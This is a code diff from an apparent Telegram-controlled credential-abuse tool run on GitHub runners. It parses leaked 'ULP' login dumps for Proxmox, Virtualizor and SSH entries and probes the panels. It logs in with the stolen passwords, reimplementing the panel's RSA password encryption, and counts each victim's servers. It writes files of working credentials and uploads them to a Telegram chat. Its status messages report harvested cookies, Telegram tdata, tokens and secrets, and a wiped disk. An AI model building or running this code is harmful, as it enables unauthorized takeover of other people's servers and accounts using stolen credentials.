-                        f"⏱ <b>Elapsed:</b> <code>{tot_elapsed}</code>",
-                    ])
-                elif is_vps:
-                    status = "VPS scan completed"
-                    if task.get("kind") == "ssh_extract":
-                        status = "SSH extraction completed"
-                    lines = [
-                        "✦ <b>Task Complete ✅</b>",
-                        "━━━━━━━━━━━━━━━━━━━━━━━━━━━━",
-                        f"📦 <b>Status:</b> {status}",
-                        f"🔎 <b>Total:</b> <code>{extra.get('total', 0)}</code>",
-                        f"🌐 <b>Reachable:</b> <code>{extra.get('reach', extra.get('valid', 0))}</code>",
-                        f"⏱ <b>Elapsed:</b> <code>{tot_elapsed}</code>",
-                        f"🖥 <b>Runner:</b> <code>github-runner</code>",
-                    ]
-                else:
-                    cookies_cnt = extra.get("cookies", 0)
-                    sent_cnt = len(extra.get("sent") or [])
-                    lines = [
-                        "✦ <b>Task Complete ✅</b>",
-                        "━━━━━━━━━━━━━━━━━━━━━━━━━━━━",
-                        "📦 <b>Status:</b> All files extracted & delivered",
-                        f"📤 <b>Files sent:</b> <code>{sent_cnt}</code>",
-                        f"🍪 <b>Sessions:</b> <code>{cookies_cnt}</code>",
-                    ]
-                    if extra.get("td_total"):
-                        lines.append(f"🗃 <b>Tdata:</b> <code>{extra['td_total']}</code>")
-                    if extra.get("tok_total"):
-                        lines.append(f"🎟 <b>Tokens:</b> <code>{extra['tok_total']}</code>")
-                    if extra.get("js_total"):
-                        lines.append(f"🗂 <b>JSON:</b> <code>{extra['js_total']}</code>")
-                    if extra.get("sec_total"):
-                        lines.append(f"🗝 <b>Secrets:</b> <code>{extra['sec_total']}</code>")
-                    lines.extend([
-                        f"🖥 <b>Runner:</b> <code>github-runner</code>",
-                        f"🧹 <b>Disk:</b> Wiped clean",
-                        f"⏱ <b>Elapsed:</b> <code>{tot_elapsed}</code>",
-                    ])
-                tg_post(TG_API + "sendMessage", tries=5, timeout=15, json={
-                    "chat_id": CHAT,
-                    "text": "\n".join(lines),
-                    "parse_mode": "HTML",
-                    "reply_markup": {
-                        "inline_keyboard": [
-                            [{"text": "« Back to Menu", "callback_data": "menu_home"}]
-                        ]
-                    }
-                })
-            except Exception as e:
-                sys.stdout.write("Send Task Complete err: %s\n" % e)
-                sys.stdout.flush()
-
     st(stage, 100 if stage == "done" else _state.get("pct", 0),
        job=task.get("job"), vm=SPECS,
        **{k: extra[k] for k in extra if k in ("err", "tried")})
@@ -2352,8 +1840,7 @@ def finish(task, stage, **extra):
                              "ck_total", "ck_live", "ck_prem", "ck_free",
                              "ck_exp", "ck_dead", "ck_err", "ck_zip", "ck_proxies",
                              "total", "reach", "invalid", "unreach",
-                             "valid", "bad", "errors",
-                             "files", "bytes", "mode")})
+                             "valid", "bad", "errors")})
     payload["pubs"] = PB[3]
     report(payload)
     PB[1] = None
@@ -2368,93 +1855,32 @@ except Exception:
     pass
 
 VPS_PANL = ":8006"
-# The proxmox parser walks the same fallback chain as the Go parser
-# (ParseVPSEntries): an explicit URL, a scheme-less host, a space separated
-# line and finally a split from the right. ULP dumps store the panels
-# scheme-less, so the scheme-less form has to be recognised too.
 VPS_LINE = re.compile(
-    r"(https?://[^\s:]+:\d{1,5}(?:/[^\s]*)?):([^/:\s]{1,64}):([^\s]{1,80})")
-VPS_HOST = re.compile(
-    r"^([a-zA-Z0-9.\-]+:\d{1,5})(?:/[^\s]*)?:([^/:\s]{1,64}):([^\s]{1,80})")
-VPS_SPACE = re.compile(
-    r"^(?:panel\s+)?([a-zA-Z0-9.\-]+:\d{1,5})\s+([^\s:/]{1,64})\s+([^\s]{1,80})$")
+    r"(https?://[^\s:]+:\d{1,5}(?:/[^\s:]*)?):([^/:\s]{1,64}):(.{1,80})")
 VPS_TUNE   = 64          # reachability threads (all vCPUs)
 VPS_CHECKS = 50          # login-check threads
 VPS_RETRY  = 2           # extra attempts for network errors
-
-def scan_targets(path, tag):
-    """The files a panel scan has to read.
-
-    A plain file is scanned as it is; a zip archive is unpacked under
-    WORK/<tag> and every inner file is scanned instead. The tag keeps the
-    two panel kinds apart so a combined scan unpacks the archive only once."""
-    with open(path, "rb") as fh:
-        magic = fh.read(4)
-    if magic != b"PK\x03\x04":
-        return [str(path)]
-    exd = WORK / tag
-    try:
-        shutil.rmtree(exd, ignore_errors=True)
-        exd.mkdir(parents=True)
-        with zipfile.ZipFile(path) as z:
-            z.extractall(exd)
-        return [os.path.join(root, fn)
-                for root, _d, fns in os.walk(str(exd)) for fn in sorted(fns)]
-    except Exception:
-        return [str(path)]
-
-
-def vps_parse_line(line):
-    """Return (url, user, pass) for one proxmox line, or None.
-
-    Mirrors the Go ParseVPSEntries fallback chain so the same dump lines are
-    picked up by both engines: an explicit URL, a space separated line, a
-    scheme-less host and finally a split from the right.
-
-    The scheme-less form is the common one: ULP dumps store the panels as
-    "host:8006:user:pass" with no scheme at all."""
-    line = line.strip()
-    host = user = pwd = ""
-    m = VPS_SPACE.search(line)
-    if m:
-        host, user, pwd = m.group(1), m.group(2), m.group(3)
-    else:
-        m = VPS_LINE.search(line)
-        if m:
-            host, user, pwd = m.group(1), m.group(2), m.group(3)
-        else:
-            m = VPS_HOST.search(line)
-            if m:
-                host, user, pwd = m.group(1), m.group(2), m.group(3)
-            else:
-                # Fallback: split from the right (host:port:user:pass).
-                parts = line.strip().split(":")
-                if len(parts) >= 4:
-                    pwd = parts[-1].strip()
-                    user = parts[-2].strip()
-                    host = ":".join(parts[:-2]).strip()
-    if not host or not user or not pwd:
-        return None
-    host, user, pwd = host.strip(), user.strip(), pwd.strip()
-    if not host.lower().startswith(("http://", "https://")):
-        host = "https://" + host
-    return host, user, pwd
-
 
 def vps_hits(path):
     """ripgrep-style panel scan — the file is STREAMED line by line, so a 3.9 GB
     dump is scanned with a few MB of RAM (loading it whole OOM-kills the runner).
     Zip archives are unpacked and every inner file is scanned the same way."""
-    return _panel_hits(scan_targets(path, "vpsun"), VPS_PANL, vps_parse_line)
-
-
-def _panel_hits(files, port, parse, msg="filtering the panel lines (streamed)…"):
-    """Stream one set of files and collect every panel line for one port.
-
-    Shared by the proxmox and the virtualizer scan so both read the file the
-    same way: line by line, never whole."""
+    with open(path, "rb") as fh:
+        magic = fh.read(4)
+    files = [str(path)]
+    if magic == b"PK\x03\x04":
+        exd = WORK / "vpsun"
+        try:
+            shutil.rmtree(exd, ignore_errors=True)
+            exd.mkdir(parents=True)
+            with zipfile.ZipFile(path) as z:
+                z.extractall(exd)
+            files = [os.path.join(root, fn)
+                     for root, _d, fns in os.walk(str(exd)) for fn in sorted(fns)]
+        except Exception:
+            files = [str(path)]
     seen, hits = set(), []
-    anchor = port.encode()
+    anchor = VPS_PANL.encode()
     for fp in files:
         try:
             fh = open(fp, "rb")
@@ -2465,15 +1891,16 @@ def _panel_hits(files, port, parse, msg="filtering the panel lines (streamed)…
             for raw in fh:
                 n += 1
                 if n % 5_000_000 == 0:
-                    tick("scan", 96, msg=msg, scanned=n, found=len(hits))
+                    tick("scan", 96, msg="filtering the panel lines (streamed)…",
+                         scanned=n, found=len(hits))
                 if anchor not in raw:
                     continue
                 line = raw.decode("utf-8", "ignore")
-                got = parse(line)
-                if not got:
+                m = VPS_LINE.search(line)
+                if not m:
                     continue
-                key = tuple(got)
-                if key in seen:
+                key = (m.group(1).strip(), m.group(2).strip(), m.group(3).strip())
+                if key in seen or not key[0] or not key[1]:
                     continue
                 seen.add(key)
                 hits.append(key)
@@ -2544,496 +1971,6 @@ def vps_login(entry):
         if attempt < VPS_RETRY:
             time.sleep(1)                           # retry: fresh attempt after 1s
     return "error", note
-
-# ── Virtualizor (/vps_virtl, /vps_verify): same streamed scan as the proxmox one ──
-
-VIRTL_PANL = ":4083"
-# The dump mixes real panel lines with junk, so the regex stays strict on the
-# port and the credential shape, but the host part stays permissive.
-VIRTL_LINE = re.compile(
-    r"(https?://[^\s:]+:\d{1,5}(?:/[^\s]*)?):([^/:\s]{1,64}):([^\s]{1,80})")
-VIRTL_HOST = re.compile(
-    r"^([a-zA-Z0-9.\-]+:\d{1,5})(?:/[^\s:]*)?:([^/:\s]{1,64}):([^\s]{1,80})")
-VIRTL_SPACE = re.compile(
-    r"^(?:panel\s+)?([a-zA-Z0-9.\-]+:\d{1,5})\s+([^\s:/]{1,64})\s+([^\s]{1,80})$")
-VIRTL_UA = "Mozilla/5.0 (Virtualizor checker)"
-VIRTL_TUNE = 64          # reachability threads
-VIRTL_CHECKS = 50        # login-check threads
-VIRTL_RETRY = 2          # extra attempts for network errors
-
-
-def virtl_parse_line(line):
-    """Return (url, user, pass) for one virtualizer line, or None.
-
-    Mirrors the Go ParseVPSEntries fallback chain so the same dump lines are
-    picked up by both engines."""
-    line = line.strip()
-    host = u = p = ""
-    for rx in (VIRTL_HOST, VIRTL_SPACE, VIRTL_LINE):
-        m = rx.search(line)
-        if m:
-            host, u, p = m.group(1).strip(), m.group(2).strip(), m.group(3).strip()
-            break
-    if not host:
-        # Fallback: split from the right (host:port:user:pass).
-        parts = line.split(":")
-        if len(parts) >= 4:
-            p = parts[-1].strip()
-            u = parts[-2].strip()
-            host = ":".join(parts[:-2]).strip()
-    if not host or not u or not p:
-        return None
-    if not host.lower().startswith(("http://", "https://")):
-        host = "https://" + host
-    if VIRTL_PANL not in host:
-        return None
-    return host, u, p
-
-
-def virtl_hits(path):
-    """Streamed panel scan — the file is read line by line, so a 3.9 GB dump is
-    scanned with a few MB of RAM. Zip archives are unpacked and every inner file
-    is scanned the same way."""
-    return _panel_hits(scan_targets(path, "virtlun"), VIRTL_PANL, virtl_parse_line,
-                       "filtering the virtualizer lines (streamed)…")
-
-
-def vps_all_hits(path):
-    """Both panel kinds and the SSH targets out of one dump, in a single
-    streamed pass.
-
-    /vps_all scans for Proxmox and Virtualizer panels and for the SSH targets
-    at the same time, so the dump is read once instead of three times and the
-    archive is unpacked once."""
-    files = scan_targets(path, "vpsallun")
-    seen_p, seen_v, seen_s = set(), set(), set()
-    proxmox, virtl, ssh = [], [], []
-    anchor_p, anchor_v = VPS_PANL.encode(), VIRTL_PANL.encode()
-    # The SSH ports are followed by a colon in a credential line, so the
-    # anchor carries it: ":22" alone would also match ":2200".
-    anchor_s = (b":22:", b":2222:")
-    for fp in files:
-        try:
-            fh = open(fp, "rb")
-        except Exception:
-            continue
-        with fh:
-            n = 0
-            for raw in fh:
-                n += 1
-                if n % 5_000_000 == 0:
-                    tick("scan", 96, msg="filtering the panel lines (streamed)…",
-                         scanned=n, found=len(proxmox) + len(virtl) + len(ssh))
-                if (anchor_p in raw or anchor_v in raw
-                        or anchor_s[0] in raw or anchor_s[1] in raw):
-                    line = raw.decode("utf-8", "ignore")
-                    if anchor_p in raw:
-                        got = vps_parse_line(line)
-                        if got and got not in seen_p:
-                            seen_p.add(got)
-                            proxmox.append(got)
-                    if anchor_v in raw:
-                        got = virtl_parse_line(line)
-                        if got and got not in seen_v:
-                            seen_v.add(got)
-                            virtl.append(got)
-                    if anchor_s[0] in raw or anchor_s[1] in raw:
-                        got = ssh_parse_line(line)
-                        if got and got not in seen_s:
-                            seen_s.add(got)
-                            ssh.append(got)
-    return proxmox, virtl, ssh
-
-
-def virtl_base_url(url):
-    """Strip the path from a panel URL.
-
-    ULP dumps carry panel URLs that already point at a page
-    ("https://host:4083/sessXXXX/index.php"). Appending "/index.php" to those
-    yields "/index.php/index.php", which answers 404 with an HTML body and
-    breaks the JSON parse. The API always lives at the root of the host."""
-    try:
-        parts = urlsplit(url)
-        if not parts.netloc:
-            return url.rstrip("/")
-        return urlunsplit((parts.scheme, parts.netloc, "", "", "")).rstrip("/")
-    except Exception:
-        return url.rstrip("/")
-
-
-def virtl_endpoint(url):
-    """The JSON login endpoint for a panel."""
-    return virtl_base_url(url) + "/index.php?api=json&act=login"
-
-
-def _der_read(buf, pos):
-    """Read one DER TLV. Returns (tag, content, next_pos)."""
-    tag = buf[pos]
-    pos += 1
-    n = buf[pos]
-    pos += 1
-    if n & 0x80:
-        k = n & 0x7F
-        n = int.from_bytes(buf[pos:pos + k], "big")
-        pos += k
-    return tag, buf[pos:pos + n], pos + n
-
-
-def virtl_rsa_encrypt(pubkey_pem, password):
-    """Encrypt the password with the panel's RSA key, PKCS#1 v1.5.
-
-    The runner has no crypto library, so the padding and the modular
-    exponentiation are done by hand. The result is the base64 of the DER
-    ciphertext, which is what the panel's own JS sends."""
-    body = "".join(line.strip() for line in pubkey_pem.strip().splitlines()[1:-1])
-    der = base64.b64decode(body)
-    # SubjectPublicKeyInfo ::= SEQUENCE { algorithm, subjectPublicKey BIT STRING }
-    _tag, spki, _ = _der_read(der, 0)
-    _tag, _alg, p = _der_read(spki, 0)
-    _tag, bits, _ = _der_read(spki, p)
-    rsa = bits[1:]                      # drop the unused-bits byte
-    # RSAPublicKey ::= SEQUENCE { modulus INTEGER, publicExponent INTEGER }
-    _tag, seq, _ = _der_read(rsa, 0)
-    _tag, mod_b, p = _der_read(seq, 0)
-    _tag, exp_b, _ = _der_read(seq, p)
-
-    n = int.from_bytes(mod_b, "big")
-    e = int.from_bytes(exp_b, "big")
-    k = (n.bit_length() + 7) // 8
-
-    msg = password.encode("utf-8")
-    if len(msg) > k - 11:
-        raise ValueError("password too long for the panel key")
-
-    ps_len = k - len(msg) - 3
-    pool = bytearray()
-    while len(pool) < ps_len:
-        pool += bytes(b for b in os.urandom(ps_len) if b != 0)
-    ps = bytes(pool[:ps_len])
-
-    em = b"\x00\x02" + ps + b"\x00" + msg
-    ct = pow(int.from_bytes(em, "big"), e, n)
-    return base64.b64encode(ct.to_bytes(k, "big")).decode()
-
-
-def virtl_probe(entry):
-    """('ok'|'invalid'|'dead', note) — is the panel up and really Virtualizor?"""
-    url, user, pwd = entry
-    endpoint = virtl_endpoint(url)
-    try:
-        r = requests.get(endpoint, timeout=8, verify=False, allow_redirects=True,
-                         headers={"User-Agent": VIRTL_UA})
-    except Exception as e:
-        return "dead", type(e).__name__
-    if r.status_code >= 500:
-        return "dead", "HTTP %s" % r.status_code
-    body = (r.text or "")[:20000]
-    server = (r.headers.get("Server") or "").lower()
-    try:
-        pk = ((r.json() or {}).get("pubkey") or "")
-    except Exception:
-        pk = ""
-    if "virtualizor" in server or "BEGIN PUBLIC KEY" in pk:
-        return "ok", "HTTP %s" % r.status_code
-    low = body.lower()
-    if "virtualizor" in low or "webvirt" in low:
-        return "ok", "HTTP %s" % r.status_code
-    return "invalid", "HTTP %s" % r.status_code
-
-
-def virtl_login(entry):
-    """('valid'|'bad'|'error', note, vps_count) — logs into one panel.
-
-    The panel answers 200 with JSON for every outcome, so the success signal is
-    the "redirect" field: a successful login returns the session path the
-    browser should follow ("/sessXXXX/index.php?"), a rejected login returns no
-    redirect at all.
-
-    A rejected login is never retried: the panel counts every failed attempt
-    against a quota and locks the account out after five."""
-    url, user, pwd = entry
-    endpoint = virtl_endpoint(url)
-    sess = requests.Session()
-    sess.verify = False
-    sess.headers.update({"User-Agent": VIRTL_UA,
-                         "X-Requested-With": "XMLHttpRequest"})
-
-    note = "no attempt"
-    for attempt in range(1 + VIRTL_RETRY):
-        pubkey = ""
-        try:
-            r = sess.get(endpoint, timeout=10)
-            try:
-                pubkey = ((r.json() or {}).get("pubkey") or "")
-            except Exception:
-                pubkey = ""
-        except Exception as e:
-            note = "%s: %s" % (type(e).__name__, str(e)[:60])
-            if attempt < VIRTL_RETRY:
-                time.sleep(1)
-            continue
-
-        payload = {"username": user, "password": pwd, "login": "1"}
-        if pubkey:
-            try:
-                payload["encrypted_password"] = virtl_rsa_encrypt(pubkey, pwd)
-            except Exception as e:
-                note = "encrypt: %s" % str(e)[:60]
-
-        try:
-            r = sess.post(endpoint, timeout=12, data=payload)
-        except Exception as e:
-            note = "%s: %s" % (type(e).__name__, str(e)[:60])
-            if attempt < VIRTL_RETRY:
-                time.sleep(1)
-            continue
-        if r.status_code >= 500:
-            note = "HTTP %s" % r.status_code
-            if attempt < VIRTL_RETRY:
-                time.sleep(1)
-            continue
-        try:
-            d = r.json() or {}
-        except Exception:
-            return "error", "unparseable response", 0
-
-        if d.get("error"):
-            err = d.get("error")
-            if isinstance(err, list):
-                err = "; ".join(str(x) for x in err)
-            return "bad", str(err)[:80], 0
-
-        if d.get("redirect"):
-            return "valid", "", virtl_count_vps(sess, url)
-
-        uid = str(d.get("uid") or "").strip()
-        uname = str(d.get("username") or "").strip()
-        if (uid.isdigit() and int(uid) > 0) or uname:
-            return "valid", "", virtl_count_vps(sess, url)
-
-        return "bad", "login rejected", 0
-    return "error", note, 0
-
-
-def virtl_count_vps(sess, base_url):
-    """How many virtual servers the account can see.
-
-    The panel reports the number in its "counts" object ("counts":{"vps":"1"}),
-    not in a list. The value is a string on every panel that was checked."""
-    endpoint = virtl_base_url(base_url) + "/index.php?api=json&act=vps"
-    try:
-        r = sess.get(endpoint, timeout=10)
-        if r.status_code >= 500:
-            return 0
-        d = r.json() or {}
-    except Exception:
-        return 0
-    counts = d.get("counts")
-    if isinstance(counts, dict):
-        raw = counts.get("vps")
-        if isinstance(raw, dict):
-            raw = raw.get("count")
-        try:
-            n = int(str(raw).strip())
-            if n > 0:
-                return n
-        except Exception:
-            pass
-    try:
-        return int(str(d.get("vps") or 0).strip())
-    except Exception:
-        return 0
-
-
-# ── SSH (/ssh_extract, /ssh_verify): the credential lines of an SSH host ───
-
-# The ports an SSH credential line may point at. The extraction and the
-# verification share this list, so what /ssh_extract finds is exactly what
-# the checker checks.
-SSH_PORTS = ("22", "2222")
-
-
-def ssh_parse_line(line):
-    """Return (host, port, user, pass) for one SSH line, or None.
-
-    A line is "host:port:user:pass". The port must be one of SSH_PORTS, so a
-    panel line or a proxy line never sneaks into the SSH results. An optional
-    ssh:// prefix is accepted and dropped, and an IPv6 host may be bracketed.
-
-    Mirrors the Go ParseSSHEntries so both engines read the same lines out of
-    the same dump. The split is capped at three so a password that contains a
-    colon survives intact."""
-    line = (line or "").strip()
-    if not line or line.startswith("#"):
-        return None
-    if line[:6].lower() == "ssh://":
-        line = line[6:]
-
-    if line.startswith("["):
-        end = line.find("]")
-        if end < 0:
-            return None
-        host = line[1:end]
-        rest = line[end + 1:]
-        if not rest.startswith(":"):
-            return None
-        parts = rest[1:].split(":", 2)
-        if len(parts) != 3:
-            return None
-        port, user, passwd = parts
-    else:
-        parts = line.split(":", 3)
-        if len(parts) != 4:
-            return None
-        host, port, user, passwd = parts
-
-    host, port = host.strip(), port.strip()
-    user, passwd = user.strip(), passwd.strip()
-    if not host or not user or not passwd:
-        return None
-    if any(c.isspace() for c in host):
-        return None
-    if port not in SSH_PORTS:
-        return None
-    return host, port, user, passwd
-
-
-def ssh_hits(path):
-    """Every SSH credential line of a file, read in one streamed pass.
-
-    The file is read line by line, so a multi gigabyte dump costs a few MB of
-    RAM. Zip archives are unpacked and every inner file is read the same
-    way."""
-    return _ssh_hits(scan_targets(path, "sshun"))
-
-
-def _ssh_hits(files):
-    seen, hits = set(), []
-    for fp in files:
-        try:
-            fh = open(fp, "rb")
-        except Exception:
-            continue
-        with fh:
-            n = 0
-            for raw in fh:
-                n += 1
-                if n % 5_000_000 == 0:
-                    tick("scan", 96, msg="filtering the ssh lines (streamed)…",
-                         scanned=n, found=len(hits))
-                got = ssh_parse_line(raw.decode("utf-8", "ignore"))
-                if not got:
-                    continue
-                if got in seen:
-                    continue
-                seen.add(got)
-                hits.append(got)
-    return hits
-
-
-def write_ssh_list(path, entries, title="SSH — EXTRACTED TARGETS"):
-    """Write an extracted SSH list: one host:port:user:pass per line.
-
-    The shape is the one the checker reads, so the list can be fed straight
-    back into /ssh_verify."""
-    with open(path, "w", encoding="utf-8", errors="ignore") as fh:
-        fh.write("=== %s ===\n" % title)
-        fh.write("Count : %d\n" % len(entries))
-        fh.write("Ports : %s\n" % ", ".join(SSH_PORTS))
-        fh.write("Date  : %s\n\n" % time.strftime("%Y-%m-%d %H:%M:%S"))
-        for e in entries:
-            fh.write("%s:%s:%s:%s\n" % (e[0], e[1], e[2], e[3]))
-    return path
-
-
-def write_working(path, entries, kind):
-    """Write the working credentials as a separate txt.
-
-    The report keeps every outcome so nothing is lost; this file holds only
-    the panels that actually accepted the login, in the same url:user:pass
-    shape the scan commands produce."""
-    if not entries:
-        return None
-    with open(path, "w", encoding="utf-8", errors="ignore") as fh:
-        fh.write("=== %s — WORKING CREDENTIALS ===\n" % kind)
-        fh.write("Count : %d\n" % len(entries))
-        fh.write("Date  : %s\n\n" % time.strftime("%Y-%m-%d %H:%M:%S"))
-        for e in entries:
-            fh.write("%s:%s:%s\n" % (e[0], e[1], e[2]))
-    return path
-
-
-def write_vps_all_working(proxmox, virtl):
-    """The working credentials of a combined scan, one file per panel kind.
-
-    The two kinds must never share a file: a Virtualizer panel fed into the
-    Proxmox checker (or the other way round) is a wrong probe against a
-    foreign port, and one scan must never overwrite the other's result."""
-    pw = write_working(str(OUT / "vps_all_proxmox_working.txt"),
-                       [e for e in proxmox], "VPS ALL — PROXMOX")
-    vw = write_working(str(OUT / "vps_all_virtl_working.txt"),
-                       [e for e in virtl], "VPS ALL — VIRTUALIZER")
-    return pw, vw
-
-
-def write_vps_all_report(path, title, p_total, p_ok, p_inval, p_dead,
-                          v_total, v_ok, v_inval, v_dead, extra_lines=(),
-                          src_of=None, ssh=(), ssh_of=None):
-    """Write the combined report: one section per panel kind.
-
-    The two kinds stay in separate sections, so the result of one scan can
-    never be mistaken for the other and neither can overwrite the other.
-
-    src_of maps a working entry to the file it came from. It is set for a
-    batch, where the same panel can appear in more than one file.
-
-    ssh holds the extracted SSH targets. They are listed in their own
-    section: they were only extracted, never verified, so they must not look
-    like a working result."""
-    def _entry(e, note, ok=False):
-        label = ("  [%s]" % src_of(e)) if src_of else ""
-        if ok:
-            return "%s:%s:%s%s\n" % (e[0], e[1], e[2], label)
-        return "%s:%s:%s  (%s)%s\n" % (e[0], e[1], e[2], note, label)
-
-    def _ssh_entry(e):
-        label = ("  [%s]" % ssh_of(e)) if ssh_of else ""
-        return "%s:%s:%s:%s%s\n" % (e[0], e[1], e[2], e[3], label)
-
-    with open(path, "w", encoding="utf-8", errors="ignore") as fh:
-        fh.write("=== VPS ALL — %s ===\n" % title)
-        for line in extra_lines:
-            fh.write("%s\n" % line)
-        fh.write("Proxmox extracted     : %d\n"
-                 "Proxmox reachable     : %d\n"
-                 "Proxmox not proxmox   : %d\n"
-                 "Proxmox dead          : %d\n"
-                 "Virtualizer extracted : %d\n"
-                 "Virtualizer reachable : %d\n"
-                 "Virtualizer not virtl : %d\n"
-                 "Virtualizer dead      : %d\n"
-                 "SSH extracted         : %d\n"
-                 "Date                  : %s\n\n"
-                 "=== PROXMOX REACHABLE ===\n%s\n"
-                 "=== PROXMOX NOT PROXMOX ===\n%s\n"
-                 "=== PROXMOX DEAD / UNREACHABLE ===\n%s\n\n"
-                 "=== VIRTUALIZER REACHABLE ===\n%s\n"
-                 "=== VIRTUALIZER NOT VIRTUALIZER ===\n%s\n"
-                 "=== VIRTUALIZER DEAD / UNREACHABLE ===\n%s\n\n"
-                 "=== SSH TARGETS (port 22 / 2222) ===\n%s\n" % (
-                     p_total, len(p_ok), len(p_inval), len(p_dead),
-                     v_total, len(v_ok), len(v_inval), len(v_dead),
-                     len(ssh),
-                     time.strftime("%Y-%m-%d %H:%M:%S"),
-                     "".join(_entry(e, n, ok=True) for (e, n) in p_ok),
-                     "".join(_entry(e, n) for (e, n) in p_inval),
-                     "".join(_entry(e, n) for (e, n) in p_dead),
-                     "".join(_entry(e, n, ok=True) for (e, n) in v_ok),
-                     "".join(_entry(e, n) for (e, n) in v_inval),
-                     "".join(_entry(e, n) for (e, n) in v_dead),
-                     "".join(_ssh_entry(e) for e in ssh)))
-    return path
-
 
 def tg_pull(fid, path):
     """Download a Telegram document with the injected BOT_TOKEN."""
@@ -3113,12 +2050,8 @@ def process_vps(task):
         st("vps_pack", 99, total=len(hits), ok=len(ok))
         sent = upload(str(rf),
                       "VPS PROMOX — reachable %s/%s panels" % (len(ok), len(hits)))
-        wf = write_working(str(OUT / "vps_promox_working.txt"),
-                            [e for (e, _n) in ok], "VPS PROMOX")
-        sent2 = upload(wf, "✅ VPS PROMOX — %s working panels" % len(ok)) if wf else 0
         finish(task, "done", total=len(hits), reach=len(ok),
-               invalid=len(inval), unreach=len(dead), sent=1 if sent else 0,
-               working=len(ok))
+               invalid=len(inval), unreach=len(dead), sent=1 if sent else 0)
         return
 
     if kind == "vps_check":
@@ -3161,797 +2094,11 @@ def process_vps(task):
         sent = upload(str(rp),
                       "VPS CHECK — valid %s / bad %s / errors %s"
                       % (len(valid), len(bad), len(err)))
-        wf = write_working(str(OUT / "vps_check_working.txt"),
-                            [e for (e, _n) in valid], "VPS CHECK")
-        sent2 = upload(wf, "✅ VPS CHECK — %s working panels" % len(valid)) if wf else 0
         finish(task, "done", total=len(entries), valid=len(valid),
-               bad=len(bad), errors=len(err), sent=1 if sent else 0,
-               working=len(valid))
-        return
-
-    if kind == "vps_virtl":
-        if task.get("url"):
-            arc = download(task["url"])
-            if arc is None:
-                finish(task, "error", err=_state.get("err") or "download failed")
-                return
-            path = str(arc)
-        elif task.get("file_id"):
-            path = tg_pull(task["file_id"], str(WORK / "virtl_src.dat"))
-        else:
-            finish(task, "error", err="no source — send an ulp link or a file"); return
-        st("scan", 96, msg="filtering the virtualizer lines (streamed)…", file=Path(path).name)
-        hits = virtl_hits(path)
-        if not hits:
-            finish(task, "error", err="no virtualizer url:user:pass lines in the source")
-            return
-        st("vps_probe", 2, total=len(hits), ok=0, invalid=0, dead=0)
-        ok, inval, dead = [], [], []
-        done = [0]
-        def _probe(e):
-            res = virtl_probe(e)
-            done[0] += 1
-            (ok if res[0] == "ok" else inval if res[0] == "invalid" else dead).append((e, res[1]))
-            tick("vps_probe", _vps_pct(done[0], len(hits)),
-                 total=len(hits), ok=len(ok), invalid=len(inval), dead=len(dead),
-                 threads=VIRTL_TUNE,
-                 speed="%0.1f/s" % (done[0] / max(0.5, time.time() - t0)),
-                 eta=ft((time.time() - t0) / max(1, done[0]) * (len(hits) - done[0])),
-                 elapsed=ft(time.time() - t0))
-        with ThreadPoolExecutor(max_workers=VIRTL_TUNE) as ex:
-            list(ex.map(_probe, hits))
-        if stop():
-            finish(task, "cancelled"); return
-        rf = OUT / "vps_virtl_results.txt"
-        with open(rf, "w", encoding="utf-8", errors="ignore") as fh:
-            fh.write("=== VPS VIRTUALIZER SCAN — SUMMARY ===\n"
-                     "Extracted   : %d\n"
-                     "Reachable   : %d\n"
-                     "Not Virtualizor : %d\n"
-                     "Dead        : %d\n"
-                     "Date        : %s\n\n"
-                     "=== REACHABLE ===\n%s\n"
-                     "=== NOT VIRTUALIZOR ===\n%s\n"
-                     "=== DEAD / UNREACHABLE ===\n%s\n" % (
-                         len(hits), len(ok), len(inval), len(dead),
-                         time.strftime("%Y-%m-%d %H:%M:%S"),
-                         "".join("%s:%s:%s\n" % e for (e, _n) in ok),
-                         "".join("%s:%s:%s  (%s)\n" % (e[0], e[1], e[2], n)
-                                 for (e, n) in inval),
-                         "".join("%s:%s:%s  (%s)\n" % (e[0], e[1], e[2], n)
-                                 for (e, n) in dead)))
-        st("vps_pack", 99, total=len(hits), ok=len(ok))
-        sent = upload(str(rf),
-                      "VPS VIRTUALIZER — reachable %s/%s panels" % (len(ok), len(hits)))
-        wf = write_working(str(OUT / "vps_virtl_working.txt"),
-                            [e for (e, _n) in ok], "VPS VIRTUALIZER")
-        sent2 = upload(wf, "✅ VPS VIRTUALIZER — %s working panels" % len(ok)) if wf else 0
-        finish(task, "done", total=len(hits), reach=len(ok),
-               invalid=len(inval), unreach=len(dead), sent=1 if sent else 0,
-               working=len(ok))
-        return
-
-    if kind == "vps_all":
-        if task.get("url"):
-            arc = download(task["url"])
-            if arc is None:
-                finish(task, "error", err=_state.get("err") or "download failed")
-                return
-            path = str(arc)
-        elif task.get("file_id"):
-            path = tg_pull(task["file_id"], str(WORK / "vps_all_src.dat"))
-        else:
-            finish(task, "error", err="no source — send an ulp link or a file"); return
-        st("scan", 96, msg="filtering the panel lines (streamed)…", file=Path(path).name)
-        proxmox_hits, virtl_hits, ssh_entries = vps_all_hits(path)
-        if not proxmox_hits and not virtl_hits and not ssh_entries:
-            finish(task, "error", err="no panel url:user:pass lines in the source")
-            return
-
-        # Both panel kinds are probed from the same download. The proxmox
-        # probe looks for a Proxmox UI, the virtualizer probe for a
-        # Virtualizor API, so each kind keeps its own prober.
-        total = len(proxmox_hits) + len(virtl_hits)
-        st("vps_probe", 2, total=total, ok=0, invalid=0, dead=0)
-        p_ok, p_inval, p_dead = [], [], []
-        v_ok, v_inval, v_dead = [], [], []
-        done = [0]
-        def _probe(kindname, e):
-            res = vps_probe(e) if kindname == "proxmox" else virtl_probe(e)
-            done[0] += 1
-            if kindname == "proxmox":
-                (p_ok if res[0] == "ok" else p_inval if res[0] == "invalid" else p_dead).append((e, res[1]))
-            else:
-                (v_ok if res[0] == "ok" else v_inval if res[0] == "invalid" else v_dead).append((e, res[1]))
-            tick("vps_probe", _vps_pct(done[0], total),
-                 total=total, ok=len(p_ok) + len(v_ok),
-                 invalid=len(p_inval) + len(v_inval), dead=len(p_dead) + len(v_dead),
-                 threads=VPS_TUNE,
-                 speed="%0.1f/s" % (done[0] / max(0.5, time.time() - t0)),
-                 eta=ft((time.time() - t0) / max(1, done[0]) * (total - done[0])),
-                 elapsed=ft(time.time() - t0))
-        with ThreadPoolExecutor(max_workers=VPS_TUNE) as ex:
-            list(ex.map(lambda t: _probe(t[0], t[1]),
-                        [("proxmox", e) for e in proxmox_hits] +
-                        [("virtl", e) for e in virtl_hits]))
-        if stop():
-            finish(task, "cancelled"); return
-
-        rf = OUT / "vps_all_results.txt"
